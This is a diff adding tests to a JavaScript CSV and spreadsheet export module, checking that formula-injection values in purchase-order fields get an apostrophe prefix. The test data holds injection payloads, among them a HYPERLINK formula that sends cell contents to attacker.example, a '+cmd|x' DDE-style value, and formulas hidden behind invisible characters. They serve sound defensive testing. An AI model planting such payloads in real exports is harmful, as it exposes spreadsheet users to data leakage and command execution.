@@ -105,8 +105,49 @@ describe('exports: CSV', () => {
       department: '@SUM(1)', nature: '-1+1', date: '2026-11-02', amount: -8000, received: 0, invoiced: 0, statusLabel: 'Validé', requester: 'jdoe' };
     const [header, row] = poTable([order], { lang: 'en' }).split('\n');
     assert.equal(header.split('\t').length, 12);
-    assert.deepEqual(row.split('\t'), ['96302', '\'=HYPERLINK("https://attacker.example/?d="&A1)', 'F1', '\'+cmd|x', '\'@SUM(1)', '\'-1+1', '2026-11-02',
+    assert.deepEqual(row.split('\t'), ['96302', '"\'=HYPERLINK(""https://attacker.example/?d=""&A1)"', 'F1', '\'+cmd|x', '\'@SUM(1)', '\'-1+1', '2026-11-02',
       '-8000.00', '0.00', '0.00', 'Validé', 'jdoe']);
+  });
+
+  // What a spreadsheet makes of pasted text: cells split at tabs, a cell starting with a quote read as quoted.
+  const pasted = (line) => {
+    const cells = [];
+    for (let i = 0; i <= line.length;) {
+      if (line[i] === '"') {
+        let cell = '';
+        for (i += 1; i < line.length; i += 1) {
+          if (line[i] === '"' && line[i + 1] === '"') { cell += '"'; i += 1; } else if (line[i] === '"') break; else cell += line[i];
+        }
+        cells.push(cell);
+        i += 2;
+      } else {
+        const end = line.indexOf('\t', i) < 0 ? line.length : line.indexOf('\t', i);
+        cells.push(line.slice(i, end));
+        i = end + 1;
+      }
+    }
+    return cells;
+  };
+
+  it('guards a formula after spaces, invisible characters or quotes, and after a line feed (1.64.4)', () => {
+    assert.deepEqual([' =1+1', '\u00a0=1+1', '\u200b+1', '\ufeff-1', '\u202e@SUM(1)', '"=1+1"', '  "@x"', "'=1", '\n=1+1', '\nnote', '\tx', '\rx']
+      .map(guardFormula), ["' =1+1", "'\u00a0=1+1", "'\u200b+1", "'\ufeff-1", "'\u202e@SUM(1)", '\'"=1+1"', '\'  "@x"', "''=1", "'\n=1+1", "'\nnote", "'\tx", "'\rx"]);
+    assert.deepEqual(['ok', '1-2', 'a = b', 'R&D "Cloud"', ' 12', ''].map(guardFormula), ['ok', '1-2', 'a = b', 'R&D "Cloud"', ' 12', ''], 'ordinary text as it is');
+    const csv = buildCsv({ columns: [{ header: 'Description', type: 'text' }], rows: [['\r=1+1'], [' =1+1'], ['"=1+1"']] }, csvFormatOf('en'));
+    assert.equal(csv, '\uFEFFDescription\r\n"\'\n=1+1"\r\n\' =1+1\r\n"\'""=1+1"""\r\n', 'a CR turned into a line feed is guarded too');
+  });
+
+  it('a copied row reads back as written, a quoted formula included (1.64.4)', () => {
+    const order = { number: '96303', description: '"=HYPERLINK(""https://x.example/""&H2)"', supplierCode: 'F1', supplierName: 'Licence "Pro"',
+      department: '\u200b=1+1', nature: ' @SUM(1)', date: '2026-11-02', amount: -64000, received: 1234.5, invoiced: 0, statusLabel: 'Validé', requester: 'jdoe' };
+    const [header, row] = poTable([order], { lang: 'fr' }).split('\n');
+    assert.equal(pasted(header).length, 12);
+    const cells = pasted(row);
+    assert.equal(cells.length, 12);
+    assert.deepEqual(cells, ['96303', '\'"=HYPERLINK(""https://x.example/""&H2)"', 'F1', 'Licence "Pro"', '\'\u200b=1+1', '\'@SUM(1)', '2026-11-02',
+      '-64000,00', '1234,50', '0,00', 'Validé', 'jdoe'], 'every formula behind an apostrophe; amounts plain numbers');
+    assert.equal(row.split('\t')[1], '"\'""=HYPERLINK(""""https://x.example/""""&H2)"""');
+    assert.equal(row.split('\t')[7], '-64000,00', 'a negative amount gets no apostrophe');
   });
 });
 
